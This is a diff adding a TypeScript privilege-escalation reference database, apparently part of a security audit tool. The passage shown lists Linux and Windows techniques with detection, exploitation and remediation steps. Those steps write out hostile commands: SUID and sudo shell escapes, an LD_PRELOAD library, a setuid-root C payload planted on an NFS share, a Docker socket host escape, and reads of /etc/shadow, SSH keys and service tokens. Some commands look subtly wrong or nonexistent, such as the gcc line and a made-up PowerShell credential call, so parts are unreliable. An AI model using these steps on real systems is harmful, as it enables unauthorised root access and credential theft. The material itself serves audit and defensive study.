@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * SECURITI Enterprise Security Audit Platform
+     3→ * Privilege Escalation Database & Testing Tool
+     4→ * Port: 3135
+     5→ */
+     6→
+     7→import { serve } from "bun";
+     8→
+     9→// ============================================================================
+    10→// TYPES & INTERFACES
+    11→// ============================================================================
+    12→
+    13→interface PrivescTechnique {
+    14→  id: string;
+    15→  name: string;
+    16→  mitreTtp: string;
+    17→  description: string;
+    18→  category: string;
+    19→  severity: "critical" | "high" | "medium" | "low" | "info";
+    20→  detectionCommands: string[];
+    21→  exploitationSteps: string[];
+    22→  remediation: string;
+    23→  affectedVersions: string[];
+    24→  references: string[];
+    25→}
+    26→
+    27→interface KernelExploit {
+    28→  cveId: string;
+    29→  name: string;
+    30→  os: "linux" | "windows";
+    31→  affectedVersions: string[];
+    32→  description: string;
+    33→  exploitDbId?: number;
+    34→  severity: string;
+    35→  mitigation: string;
+    36→}
+    37→
+    38→interface GTFOBinEntry {
+    39→  binary: string;
+    40→  description: string;
+    41→  functions: GTFOBinFunction[];
+    42→  suidExamples: string[];
+    43→  sudoExamples: string[];
+    44→}
+    45→
+    46→interface GTFOBinFunction {
+    47→  function: string;
+    48→  description: string;
+    49→  code: string;
+    50→}
+    51→
+    52→interface ScanResult {
+    53→  timestamp: string;
+    54→  target: string;
+    55→  findings: Finding[];
+    56→  summary: {
+    57→    total: number;
+    58→    critical: number;
+    59→    high: number;
+    60→    medium: number;
+    61→    low: number;
+    62→    info: number;
+    63→  };
+    64→}
+    65→
+    66→interface Finding {
+    67→  id: string;
+    68→  technique: PrivescTechnique;
+    69→  status: "vulnerable" | "potential" | "safe" | "unknown";
+    70→  details: string;
+    71→  evidence?: string;
+    72→}
+    73→
+    74→// ============================================================================
+    75→// LINUX PRIVILEGE ESCALATION DATABASE
+    76→// ============================================================================
+    77→
+    78→const linuxPrivescDatabase: PrivescTechnique[] = [
+    79→  // SUID/GUID Misconfigurations
+    80→  {
+    81→    id: "LINUX-SUID-001",
+    82→    name: "SUID Binary Exploitation",
+    83→    mitreTtp: "T1548.001",
+    84→    description: "Exploiting SUID binaries that run with elevated privileges. Common targets include find, vim, nano, bash, python, perl, and custom setuid applications.",
+    85→    category: "SUID/GUID Misconfiguration",
+    86→    severity: "critical",
+    87→    detectionCommands: [
+    88→      "find / -perm -4000 -type f -exec ls -la {} \\; 2>/dev/null",
+    89→      "find / -perm -2000 -type f -exec ls -la {} \\; 2>/dev/null",
+    90→      "find / -perm -4000 -user root -type f -ls 2>/dev/null"
+    91→    ],
+    92→    exploitationSteps: [
+    93→      "Identify SUID binaries: find / -perm -4000 -type f 2>/dev/null",
+    94→      "Check if binary is known exploitable (GTFOBins)",
+    95→      "For 'find': find . -exec whoami \\;",
+    96→      "For 'vim': vim -c ':!/bin/sh'",
+    97→      "For 'bash/bash4': bash -p (if not dropping privileges)"
+    98→    ],
+    99→    remediation: "Remove unnecessary SUID bits: chmod u-s /path/to/binary. Audit all SUID binaries regularly.",
+   100→    affectedVersions: ["All Linux distributions"],
+   101→    references: ["https://gtfobins.github.io/", "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"]
+   102→  },
+   103→  {
+   104→    id: "LINUX-GUID-002",
+   105→    name: "GUID Binary Exploitation",
+   106→    mitreTtp: "T1548.001",
+   107→    description: "Exploiting SGID binaries that run with group privileges, potentially allowing access to sensitive group resources.",
+   108→    category: "SUID/GUID Misconfiguration",
+   109→    severity: "high",
+   110→    detectionCommands: [
+   111→      "find / -perm -2000 -type f -exec ls -la {} \\; 2>/dev/null"
+   112→    ],
+   113→    exploitationSteps: [
+   114→      "Find GUID binaries: find / -perm -2000 -type f 2>/dev/null",
+   115→      "Analyze group permissions gained",
+   116→      "Look for writable directories owned by the group"
+   117→    ],
+   118→    remediation: "Remove unnecessary GUID bits: chmod g-s /path/to/binary.",
+   119→    affectedVersions: ["All Linux distributions"],
+   120→    references: ["https://gtfobins.github.io/"]
+   121→  },
+   122→  
+   123→  // Cron Job Exploitation
+   124→  {
+   125→    id: "LINUX-CRON-003",
+   126→    name: "Cron Job Hijacking",
+   127→    mitreTtp: "T1053.003",
+   128→    description: "Exploiting misconfigured cron jobs running as root with writable scripts or directories. Includes wildcard injection in cron commands.",
+   129→    category: "Cron Job Exploitation",
+   130→    severity: "critical",
+   131→    detectionCommands: [
+   132→      "crontab -l 2>/dev/null",
+   133→      "cat /etc/crontab 2>/dev/null",
+   134→      "ls -la /etc/cron.d/ /etc/cron.daily/ /etc/cron.hourly/ 2>/dev/null",
+   135→      "grep -r \"\\*\" /etc/cron* 2>/dev/null | grep -v '^#'"
+   136→    ],
+   137→    exploitationSteps: [
+   138→      "List all cron jobs: crontab -l; cat /etc/crontab; ls /etc/cron.d/",
+   139→      "Check if any script/directory referenced by cron is writable",
+   140→      "If script writable: add reverse shell or add user",
+   141→      "If directory writable: create malicious script with same name",
+   142→      "Wildcard injection: create files named with flags (-e, -o, etc.)"
+   143→    ],
+   144→    remediation: "Ensure cron scripts are not writable by non-root users. Use absolute paths in cron jobs. Avoid wildcards or use -- to prevent option injection.",
+   145→    affectedVersions: ["All Linux distributions"],
+   146→    references: ["https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/#cron-jobs"]
+   147→  },
+   148→  {
+   149→    id: "LINUX-CRON-004",
+   150→    name: "Cron Path Injection",
+   151→    mitreTtp: "T1574.007",
+   152→    description: "Cron jobs using relative paths can be exploited by placing malicious executables in PATH directories that are writable.",
+   153→    category: "Cron Job Exploitation",
+   154→    severity: "high",
+   155→    detectionCommands: [
+   156→      "crontab -l 2>/dev/null",
+   157→      "cat /etc/crontab 2>/dev/null",
+   158→      "echo $PATH"
+   159→    ],
+   160→    exploitationSteps: [
+   161→      "Identify cron jobs using relative paths for executables",
+   162→      "Find writable location in PATH: find $PATH -writable -type d",
+   163→      "Place malicious binary with same name in writable path",
+   164→      "Wait for cron execution"
+   165→    ],
+   166→    remediation: "Use absolute paths for all executables in cron jobs. Set secure PATH in crontab.",
+   167→    affectedVersions: ["All Linux distributions"],
+   168→    references: []
+   169→  },
+   170→
+   171→  // Sudo Misconfigurations
+   172→  {
+   173→    id: "LINUX-SUDO-005",
+   174→    name: "NOPASSWD Sudo Configuration",
+   175→    mitreTtp: "T1548.003",
+   176→    description: "Users configured with sudo NOPASSWD can execute commands as root without authentication. May allow command chaining to get full shell.",
+   177→    category: "Sudo Misconfiguration",
+   178→    severity: "critical",
+   179→    detectionCommands: [
+   180→      "sudo -l 2>/dev/null",
+   181→      "cat /etc/sudoers 2>/dev/null",
+   182→      "cat /etc/sudoers.d/* 2>/dev/null"
+   183→    ],
+   184→    exploitationSteps: [
+   185→      "Run: sudo -l to see allowed commands",
+   186→      "If (ALL : ALL) NOPASSWD: ALL - full root access",
+   187→      "If specific commands: check for bypass possibilities",
+   188→      "Common bypasses: sudo vi -> :sh, sudo awk 'BEGIN{system(\"/bin/sh\")}'",
+   189→      "LD_PRELOAD/LD_LIBRARY_PATH injection if preserved"
+   190→    ],
+   191→    remediation: "Follow principle of least privilege. Avoid NOPASSWD where possible. Use sudoers validation tools.",
+   192→    affectedVersions: ["All Linux distributions"],
+   193→    references: ["https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/#sudo-commands"]
+   194→  },
+   195→  {
+   196→    id: "LINUX-SUDO-006",
+   197→    name: "Sudo Wildcard Abuse",
+   198→    mitreTtp: "T1548.003",
+   199→    description: "Sudo rules allowing commands with wildcards (e.g., '/bin/cat *') can be abused using argument injection techniques.",
+   200→    category: "Sudo Misconfiguration",
+   201→    severity: "high",
+   202→    detectionCommands: [
+   203→      "sudo -l 2>/dev/null | grep -i '\\*'"
+   204→    ],
+   205→    exploitationSteps: [
+   206→      "Identify wildcard sudo rules: sudo -l",
+   207→      "Use argument injection: sudo cat /root/.ssh/id_rsa /var/log/something",
+   208→      "File write via tar: sudo tar cf /etc/shadow --checkpoint=1 --checkpoint-action=exec=sh",
+   209→      "Use --options to modify program behavior"
+   210→    ],
+   211→    remediation: "Avoid wildcards in sudo rules. Specify exact file paths when possible.",
+   212→    affectedVersions: ["All Linux distributions"],
+   213→    references: []
+   214→  },
+   215→  {
+   216→    id: "LINUX-SUDO-007",
+   217→    name: "Sudo Environment Variable Preservation",
+   218→    mitreTtp: "T1548.003",
+   219→    description: "Sudo configurations preserving environment variables like LD_PRELOAD, LD_LIBRARY_PATH can lead to shared library injection.",
+   220→    category: "Sudo Misconfiguration",
+   221→    severity: "critical",
+   222→    detectionCommands: [
+   223→      "sudo -l 2>/dev/null | grep -i env_keep",
+   224→      "sudo -l 2>/dev/null | grep -i env_check"
+   225→    ],
+   226→    exploitationSteps: [
+   227→      "Check if LD_PRELOAD/LD_LIBRARY_PATH is preserved",
+   228→      "Create malicious shared library:",
+   229→      "  void _init() { system(\"/bin/bash -p\"); }",
+   230→      "Compile: gcc -shared -fPIC -o libevil.c -nostartfiles",
+   231→      "Execute: sudo LD_PRELOAD=./libevil <allowed_command>"
+   232→    ],
+   233→    remediation: "Do not preserve dangerous environment variables. Use env_reset in sudoers.",
+   234→    affectedVersions: ["All Linux distributions"],
+   235→    references: []
+   236→  },
+   237→
+   238→  // Capabilities Abuse
+   239→  {
+   240→    id: "LINUX-CAP-008",
+   241→    name: "CAP_SYS_ADMIN Capability Abuse",
+   242→    mitreTtp: "T1548.002",
+   243→    description: "Binaries with CAP_SYS_ADMIN capability can perform privileged operations including mounting filesystems and accessing raw devices.",
+   244→    category: "Capabilities Abuse",
+   245→    severity: "critical",
+   246→    detectionCommands: [
+   247→      "getcap -r / 2>/dev/null",
+   248→      "/sbin/getcap -r / 2>/dev/null"
+   249→    ],
+   250→    exploitationSteps: [
+   251→      "Find capabilities: getcap -r / 2>/dev/null",
+   252→      "CAP_SYS_ADMIN + python/perl/ruby = full root",
+   253→      "Mount with CAP_SYS_ADMIN: mount -o bind /bin/bash /tmp/bash && /tmp/bash -p",
+   254→      "Debug processes, load kernel modules, access /dev/sda"
+   255→    ],
+   256→    remediation: "Remove unnecessary capabilities. Audit capabilities regularly with getcap.",
+   257→    affectedVersions: ["Linux 2.6.26+"],
+   258→    references: ["https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/linux-capabilities"]
+   259→  },
+   260→  {
+   261→    id: "LINUX-CAP-009",
+   262→    name: "CAP_DAC_READ_SEARCH Bypass",
+   263→    mitreTtp: "T1548.002",
+   264→    description: "CAP_DAC_READ_SEARCH allows bypassing file read permission checks and directory search restrictions, enabling reading of sensitive files.",
+   265→    category: "Capabilities Abuse",
+   266→    severity: "high",
+   267→    detectionCommands: [
+   268→      "getcap -r / 2>/dev/null | grep dac_read_search"
+   269→    ],
+   270→    exploitationSteps: [
+   271→      "Find binary with CAP_DAC_READ_SEARCH",
+   272→      "Read arbitrary files: /path/to/binary /etc/shadow",
+   273→      "Search restricted directories"
+   274→    ],
+   275→    remediation: "Remove capability unless absolutely required.",
+   276→    affectedVersions: ["Linux 2.6.26+"],
+   277→    references: []
+   278→  },
+   279→  {
+   280→    id: "LINUX-CAP-010",
+   281→    name: "CAP_NET_RAW Socket Access",
+   282→    mitreTtp: "T1548.002",
+   283→    description: "CAP_NET_RAW allows raw socket access which can be used for spoofing, sniffing, and network-based attacks.",
+   284→    category: "Capabilities Abuse",
+   285→    severity: "medium",
+   286→    detectionCommands: [
+   287→      "getcap -r / 2>/dev/null | grep net_raw"
+   288→    ],
+   289→    exploitationSteps: [
+   290→      "Use raw sockets for network attacks",
+   291→      "Packet capture without tcpdump capabilities",
+   292→      "ARP spoofing, DNS poisoning"
+   293→    ],
+   294→    remediation: "Restrict CAP_NET_RAW to necessary binaries only.",
+   295→    affectedVersions: ["Linux 2.6.26+"],
+   296→    references: []
+   297→  },
+   298→
+   299→  // NFS no_root_squash
+   300→  {
+   301→    id: "LINUX-NFS-011",
+   302→    name: "NFS no_root_squash Mount",
+   303→    mitreTtp: "T1069.002",
+   304→    description: "NFS shares with no_root_squash option allow remote users to create files as root on the mounted share, enabling privilege escalation.",
+   305→    category: "NFS Exploits",
+   306→    severity: "critical",
+   307→    detectionCommands: [
+   308→      "showmount -e [target] 2>/dev/null",
+   309→      "cat /etc/fstab 2>/dev/null | grep nfs",
+   310→      "mount | grep nfs"
+   311→    ],
+   312→    exploitationSteps: [
+   313→      "Identify NFS shares: showmount -e <target>",
+   314→      "Mount share: mount -t nfs <target>:/share /mnt",
+   315→      "Create malicious SUID binary on share:",
+   316→      "  echo 'int main() { setgid(0); setuid(0); system(\"/bin/bash\"); }' > /mnt/x.c",
+   317→      "  gcc -o /mnt/x /mnt/x.c && chmod +xs /mnt/x",
+   318→      "Execute from victim machine: /mnt/x"
+   319→    ],
+   320→    remediation: "Enable root_squash on NFS exports. Restrict export permissions.",
+   321→    affectedVersions: ["All Linux with NFS support"],
+   322→    references: ["https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/#nfs-privilege-escalation"]
+   323→  },
+   324→
+   325→  // Docker/Kubernetes Escapes
+   326→  {
+   327→    id: "LINUX-Docker-012",
+   328→    name: "Docker Container Escape (Socket Mount)",
+   329→    mitreTtp: "T1611",
+   330→    description: "Access to Docker socket (/var/run/docker.sock) inside container allows full host control through Docker API.",
+   331→    category: "Container Escape",
+   332→    severity: "critical",
+   333→    detectionCommands: [
+   334→      "ls -la /var/run/docker.sock 2>/dev/null",
+   335→      "docker ps 2>/dev/null",
+   336→      "cat /proc/1/cgroup 2>/dev/null | head -5"
+   337→    ],
+   338→    exploitationSteps: [
+   339→      "Check docker socket access: ls -la /var/run/docker.sock",
+   340→      "If writable, escape using Docker API:",
+   341→      "  docker -H unix:///var/run/docker.sock run -it -v /:/host ubuntu chroot /host /bin/bash",
+   342→      "Or use curl to interact with socket directly"
+   343→    ],
+   344→    remediation: "Never mount docker.sock in containers. Run containers as non-root. Use user namespaces.",
+   345→    affectedVersions: ["Docker all versions"],
+   346→    references: ["https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/docker-security/#docker-breakout"]
+   347→  },
+   348→  {
+   349→    id: "LINUX-Docker-013",
+   350→    name: "Privileged Container Escape",
+   351→    mitreTtp: "T1611",
+   352→    description: "Containers running with --privileged flag have extended capabilities and device access, often allowing full host compromise.",
+   353→    category: "Container Escape",
+   354→    severity: "critical",
+   355→    detectionCommands: [
+   356→      "cat /proc/1/status | grep Cap 2>/dev/null",
+   357→      "fdisk -l 2>/dev/null",
+   358→      "cat /proc/self/status | grep Cap"
+   359→    ],
+   360→    exploitationSteps: [
+   361→      "Check if container is privileged: cat /proc/1/status | grep Cap",
+   362→      "If CapEff shows 0000003fffffffff, likely privileged",
+   363→      "Mount host disk: mkdir /mnt/host && mount /dev/sda1 /mnt/host",
+   364→      "Write SSH key or modify /etc/passwd on host"
+   365→    ],
+   366→    remediation: "Avoid --privileged flag. Use minimal capabilities required.",
+   367→    affectedVersions: ["Docker/Kubernetes all versions"],
+   368→    references: []
+   369→  },
+   370→  {
+   371→    id: "LINUX-K8S-014",
+   372→    name: "Kubernetes Service Account Abuse",
+   373→    mitreTtp: "T1078",
+   374→    description: "Default Kubernetes service accounts may have excessive RBAC permissions allowing pod creation, secrets access, or node control.",
+   375→    category: "Container Escape",
+   376→    severity: "high",
+   377→    detectionCommands: [
+   378→      "cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null",
+   379→      "ls -la /var/run/secrets/kubernetes.io/serviceaccount/ 2>/dev/null",
+   380→      "env | grep -i kubernetes"
+   381→    ],
+   382→    exploitationSteps: [
+   383→      "Get service account token from /var/run/secrets/kubernetes.io/serviceaccount/token",
+   384→      "Query K8s API with token to list permissions",
+   385→      "If high privileges: create pod with hostPath volume to /",
+   386→      "Access secrets, nodes, or other pods"
+   387→    ],
+   388→    remediation: "Implement RBAC properly. Don't use default service account. Minimize permissions.",
+   389→    affectedVersions: ["Kubernetes all versions"],
+   390→    references: []
+   391→  },
+   392→
+   393→  // Writable PATH Directories
+   394→  {
+   395→    id: "LINUX-PATH-015",
+   396→    name: "Writable PATH Directory",
+   397→    mitreTtp: "T1574.007",
+   398→    description: "Writable directories in PATH allow attackers to place malicious binaries that will be executed instead of legitimate ones.",
+   399→    category: "PATH Abuse",
+   400→    severity: "high",
+   401→    detectionCommands: [
+   402→      "echo $PATH",
+   403→      "find $(echo $PATH | tr ':' ' ') -writable -type d 2>/dev/null"
+   404→    ],
+   405→    exploitationSteps: [
+   406→      "Find writable PATH directories: find $PATH -writable -type d",
+   407→      "Identify commonly called binaries (e.g., ls, pwd, ssh)",
+   408→      "Create malicious binary with same name in writable dir",
+   409→      "Wait for execution or trigger it"
+   410→    ],
+   411→    remediation: "Ensure PATH doesn't contain world-writable directories. Put secure paths first.",
+   412→    affectedVersions: ["All Linux distributions"],
+   413→    references: []
+   414→  },
+   415→
+   416→  // SSH Key Misconfigurations
+   417→  {
+   418→    id: "LINUX-SSH-016",
+   419→    name: "SSH Private Key Exposure",
+   420→    mitreTtp: "T1552.004",
+   421→    description: "Unprotected SSH private keys in home directories or configuration files can be used to escalate to other accounts.",
+   422→    category: "SSH Misconfiguration",
+   423→    severity: "high",
+   424→    detectionCommands: [
+   425→      "find /home -name '*.key' -o -name '*.pem' -o -name 'id_rsa' 2>/dev/null",
+   426→      "ls -la ~/.ssh/ 2>/dev/null",
+   427→      "file ~/.ssh/* 2>/dev/null"
+   428→    ],
+   429→    exploitationSteps: [
+   430→      "Find SSH keys: find /home -name 'id_rsa' 2>/dev/null",
+   431→      "Check key permissions (should be 600)",
+   432→      "Try using keys to connect to other systems",
+   433→      "Check authorized_keys for weak trust relationships"
+   434→    ],
+   435→    remediation: "Protect SSH keys with proper permissions (600). Use SSH agents. Rotate keys regularly.",
+   436→    affectedVersions: ["All Linux with OpenSSH"],
+   437→    references: []
+   438→  },
+   439→  {
+   440→    id: "LINUX-SSH-017",
+   441→    name: "SSH Config Trust Relationships",
+   442→    mitreTtp: "T1552.004",
+   443→    description: "SSH config files may contain trusted hosts or proxy configurations that enable lateral movement and privilege escalation.",
+   444→    category: "SSH Misconfiguration",
+   445→    severity: "medium",
+   446→    detectionCommands: [
+   447→      "cat ~/.ssh/config 2>/dev/null",
+   448→      "cat ~/.ssh/known_hosts 2>/dev/null",
+   449→      "cat /etc/ssh/ssh_config 2>/dev/null"
+   450→    ],
+   451→    exploitationSteps: [
+   452→      "Review SSH config for trusted hosts",
+   453→      "Check for ProxyCommand configurations",
+   454→      "Look for certificate-based trust",
+   455→      "Test connections to configured hosts"
+   456→    ],
+   457→    remediation: "Minimize trust relationships. Review SSH configs regularly.",
+   458→    affectedVersions: ["All Linux with OpenSSH"],
+   459→    references: []
+   460→  },
+   461→
+   462→  // Kernel Exploits (CVE database entries)
+   463→  {
+   464→    id: "LINUX-KERNEL-018",
+   465→    name: "Dirty COW (CVE-2016-5195)",
+   466→    mitreTtp: "T1068",
+   467→    description: "Race condition in copy-on-write mechanism allows local privilege escalation by writing to read-only memory mappings.",
+   468→    category: "Kernel Exploit",
+   469→    severity: "critical",
+   470→    detectionCommands: [
+   471→      "uname -a",
+   472→      "cat /proc/version"
+   473→    ],
+   474→    exploitationSteps: [
+   475→      "Verify vulnerable kernel version (< 4.8.3, < 4.7.9, < 4.4.26)",
+   476→      "Compile dirtycow exploit",
+   477→      "Overwrite /etc/passwd or SUID binary",
+   478→      "Gain root shell"
+   479→    ],
+   480→    remediation: "Update kernel to patched version. Most distros released patches Nov 2016.",
+   481→    affectedVersions: ["Linux kernel < 4.8.3, < 4.7.9, < 4.4.26 (stable)"],
+   482→    references: ["https://dirtycow.ninja/", "CVE-2016-5195", "EDB 40847"]
+   483→  },
+   484→  {
+   485→    id: "LINUX-KERNEL-019",
+   486→    name: "CVE-2021-4034 (PwnKit) polkit pkexec",
+   487→    mitreTtp: "T1068",
+   488→    description: "pkexec fails to validate argc/argv, allowing local users to execute arbitrary code as root by crafting environment.",
+   489→    category: "Kernel Exploit",
+   490→    severity: "critical",
+   491→    detectionCommands: [
+   492→      "which pkexec 2>/dev/null",
+   493→      "rpm -q polkit 2>/dev/null || dpkg -l polkitd 2>/dev/null"
+   494→    ],
+   495→    exploitationSteps: [
+   496→      "Verify pkexec is installed (default on most distros since 2009)",
+   497→      "Compile PwnKit exploit (cve-2021-4034.c)",
+   498→      "Execute to gain root shell",
+   499→      "Works on all versions of polkit before fix"
+   500→    ],
+   501→    remediation: "Update polkit/pkexec immediately. Patch released Jan 2022.",
+   502→    affectedVersions: ["polkit/pkexec all versions from 2009-2021"],
+   503→    references: ["CVE-2021-4034", "https://blog.qualys.com/vulnerabilities-threat-researches/2022/01/25/cve-2021-4034-pwnkit-local-privilege-escalation-vulnerability-discovered-in-polkits-pkexec"]
+   504→  },
+   505→  {
+   506→    id: "LINUX-KERNEL-020",
+   507→    name: "CVE-2022-0847 (Dirty Pipe)",
+   508→    mitreTtp: "T1068",
+   509→    description: "Vulnerability in Linux kernel's pipe implementation allows writing to read-only files, including SUID binaries.",
+   510→    category: "Kernel Exploit",
+   511→    severity: "critical",
+   512→    detectionCommands: [
+   513→      "uname -r"
+   514→    ],
+   515→    exploitationSteps: [
+   516→      "Check kernel version (5.8+ affected, before 5.16.11, 5.15.25, 5.10.102)",
+   517→      "Compile dirty pipe exploit",
+   518→      "Overwrite SUID binary or /etc/passwd",
+   519→      "Gain root access"
+   520→    ],
+   521→    remediation: "Update kernel to patched version.",
+   522→    affectedVersions: ["Linux kernel 5.8 to 5.16.11/5.15.25/5.10.102"],
+   523→    references: ["CVE-2022-0847", "https://dirtypipe.cm4all.com/"]
+   524→  },
+   525→  {
+   526→    id: "LINUX-KERNEL-021",
+   527→    name: "CVE-2023-2640 & CVE-2023-32629 (GameOverlay)",
+   528→    mitreTtp: "T1068",
+   529→    description: "Ubuntu-specific overlayfs vulnerability allowing local privilege escalation through modprobe_path manipulation.",
+   530→    category: "Kernel Exploit",
+   531→    severity: "critical",
+   532→    detectionCommands: [
+   533→      "uname -a | grep -i ubuntu",
+   534→      "cat /etc/os-release"
+   535→    ],
+   536→    exploitationSteps: [
+   537→      "Verify Ubuntu system with vulnerable kernel",
+   538→      "Use GameOverlay exploit chain",
+   539→      "Override modprobe_path",
+   540→      "Gain root shell"
+   541→    ],
+   542→    remediation: "Update Ubuntu packages immediately.",
+   543→    affectedVersions: ["Ubuntu various versions"],
+   544→    references: ["CVE-2023-2640", "CVE-2023-32629"]
+   545→  }
+   546→];
+   547→
+   548→// ============================================================================
+   549→// WINDOWS PRIVILEGE ESCALATION DATABASE
+   550→// ============================================================================
+   551→
+   552→const windowsPrivescDatabase: PrivescTechnique[] = [
+   553→  // Unquoted Service Paths
+   554→  {
+   555→    id: "WIN-SVC-001",
+   556→    name: "Unquoted Service Path",
+   557→    mitreTtp: "T1574.009",
+   558→    description: "Service executable paths without quotes containing spaces can be exploited by placing malicious executables in intermediate directories.",
+   559→    category: "Service Misconfiguration",
+   560→    severity: "high",
+   561→    detectionCommands: [
+   562→      "wmic service where \"pathname like '% %' and not pathname like '%\"%'\" get name,displayname,pathname,startmode 2>nul",
+   563→      "sc query state= active | findstr /i pid",
+   564→      "Get-CimInstance Win32_Service | Where-Object {$_.PathName -like '* *' -and $_.PathName -notlike '\"*\"'}"
+   565→    ],
+   566→    exploitationSteps: [
+   567→      "Identify unquoted services: wmic service query",
+   568→      "Check write permissions to intermediate folders",
+   569→      "Place malicious executable matching next path segment",
+   570→      "Restart service or wait for reboot"
+   571→    ],
+   572→    remediation: "Quote all service paths. Example: change C:\\Program Files\\service.exe to \"C:\\Program Files\\service.exe\"",
+   573→    affectedVersions: ["Windows XP - Windows 11 / Server 2003 - 2022"],
+   574→    references: ["https://support.microsoft.com/en-us/topic/description-of-quotation-rules-for-service-pathnames-27e35627-b4e4-42ee-a192-fcc85b0e149c"]
+   575→  },
+   576→
+   577→  // AlwaysInstallElevated
+   578→  {
+   579→    id: "WIN-REG-002",
+   580→    name: "AlwaysInstallElevated",
+   581→    mitreTtp: "T1548.002",
+   582→    description: "Windows Installer settings allowing any user to install MSI packages with SYSTEM privileges.",
+   583→    category: "Registry Misconfiguration",
+   584→    severity: "critical",
+   585→    detectionCommands: [
+   586→      "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul",
+   587→      "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul",
+   588→      "Get-ItemProperty -Path HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer -Name AlwaysInstallElevated 2>$null"
+   589→    ],
+   590→    exploitationSteps: [
+   591→      "Check both registry locations for value of 1",
+   592→      "Generate malicious MSI package (msfvenom or custom)",
+   593→      "Install package: msiexec /quiet /qn /i evil.msi",
+   594→      "Payload runs as SYSTEM"
+   595→    ],
+   596→    remediation: "Set both registry values to 0 or remove them entirely.",
+   597→    affectedVersions: ["Windows XP - Windows 11"],
+   598→    references: ["https://book.hacktricks.wiki/windows-hardening/privilege-escalation/#alwaysinstallelevated"]
+   599→  },
+   600→
+   601→  // Stored Credentials
+   602→  {
+   603→    id: "WIN-CRED-003",
+   604→    name: "Stored Credentials (Credential Manager)",
+   605→    mitreTtp: "T1555.004",
+   606→    description: "Windows Credential Manager may store passwords, including domain credentials, that can be extracted.",
+   607→    category: "Stored Credentials",
+   608→    severity: "high",
+   609→    detectionCommands: [
+   610→      "cmdkey /list 2>nul",
+   611→      "runas /showplts 2>nul",
+   612→      "[System.Management.Credential]::LoadCredentials() | Format-List *"
+   613→    ],
+   614→    exploitationSteps: [
+   615→      "List stored credentials: cmdkey /list",
+   616→      "Extract credentials using various methods:",
+   617→      "  - mimikatz: vault::cred /list",
+   618→      "  - PowerShell: Extract from credential blob",
+   619→      "Use credentials for lateral movement or escalation"
+   620→    ],
+   621→    remediation: "Avoid storing credentials. Use centralized credential management. Clear credentials after use.",
+   622→    affectedVersions: ["Windows 7+"],
+   623→    references: []
+   624→  },
+   625→  {
+   626→    id: "WIN-CRED-004",
+   627→    name: "Saved RDP/autologon Credentials",
+   628→    mitreTtp: "T1555.004",
+   629→    description: "Registry may contain plaintext saved credentials for autologon, RDP sessions, and other services.",
+   630→    category: "Stored Credentials",
+   631→    severity: "high",
+   632→    detectionCommands: [
+   633→      "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" 2>nul",
+   634→      "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v DisableRestrictedAdminOutboundCreds 2>nul",
+   635→      "dir /a C:\\Users\\%USERNAME%\\AppData\\Local\\Microsoft\\Credentials\\ 2>nul"
+   636→    ],
+   637→    exploitationSteps: [
+   638→      "Check Winlogon registry for DefaultUserName/DefaultPassword",
+   639→      "Extract saved RDP credentials",
+   640→      "Decrypt Credential Manager blobs",
+   641→      "Use DPAPI master key if available"
+   642→    ],
+   643→    remediation: "Don't use autologon. Clear saved credentials. Enable Restricted Admin mode for RDP.",
+   644→    affectedVersions: ["Windows XP+"],
+   645→    references: []
+   646→  },
+   647→
+   648→  // Token Impersonation (Potato Family)
+   649→  {
+   650→    id: "WIN-TOKEN-005",
+   651→    name: "Hot Potato / Potato Family",
+   652→    mitreTtp: "T1134.001",
+   653→    description: "Token impersonation attacks exploiting COM/DCOM, NTLM relay, or local privilege escalation through token manipulation.",
+   654→    category: "Token Impersonation",
+   655→    severity: "critical",
+   656→    detectionCommands: [
+   657→      "whoami /priv 2>nul",
+   658→      "whoami /groups 2>nul",
+   659→      "query user 2>nul"
+   660→    ],
+   661→    exploitationSteps: [
+   662→      "Check for SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege",
+   663→      "Choose appropriate variant based on OS/version:",
+   664→      "  - Hot Potato (older Win 10/Server 2016)",
+   665→      "  - Juicy Potato (Win 10/Server 2016+)",
+   666→      "  - Sweet Potato (COM elevation)",
+   667→      "  - PrintSpoofer (Printer bug)",
+   668→      "  - God Potato (CLSID abuse)",
+   669→      "Run exploit to gain SYSTEM token"
+   670→    ],
+   671→    remediation: "Keep system updated. Remove unnecessary privileges from service accounts.",
+   672→    affectedVersions: ["Windows Vista - Windows 11 (variant dependent)"],
+   673→    references: ["https://github.com/antonioCoco/JuicyPotatoNG", "https://github.com/BeichenDream/GodPotato"]
+   674→  },
+   675→  {
+   676→    id: "WIN-TOKEN-006",
+   677→    name: "PrintSpoofer Exploit",
+   678→    mitreTtp: "T1134.001",
+   679→    description: "Abuses Print Spooler service to impersonate SYSTEM account by triggering RPC authentication callback.",
+   680→    category: "Token Impersonation",
+   681→    severity: "critical",
+   682→    detectionCommands: [
+   683→      "whoami /priv | findstr Impersonate",
+   684→      "sc query spooler 2>nul"
+   685→    ],
+   686→    exploitationSteps: [
+   687→      "Verify SeImpersonatePrivilege present",
+   688→      "Check if Print Spooler is running",
+   689→      "Run PrintSpoofer.exe -i -c cmd.exe",
+   690→      "Receive SYSTEM shell"
+   691→    ],
+   692→    remediation: "Disable Print Spooler if not needed. Apply security updates.",
+   693→    affectedVersions: ["Windows Server 2012+, Windows 10+"],
+   694→    references: ["https://github.com/itm4n/PrintSpoofer"]
+   695→  },
+   696→
+   697→  // DLL Hijacking
+   698→  {
+   699→    id: "WIN-DLL-007",
+   700→    name: "DLL Search Order Hijacking",
+   701→    mitreTtp: "T1574.001",
+   702→    description: "Applications loading DLLs without specifying full path can be tricked into loading malicious DLLs from attacker-controlled directories.",
+   703→    category: "DLL Hijacking",
+   704→    severity: "high",
+   705→    detectionCommands: [
+   706→      "wmic process where \"executablePath is not null\" get executablePath,commandline 2>nul | findstr /i '.exe'",
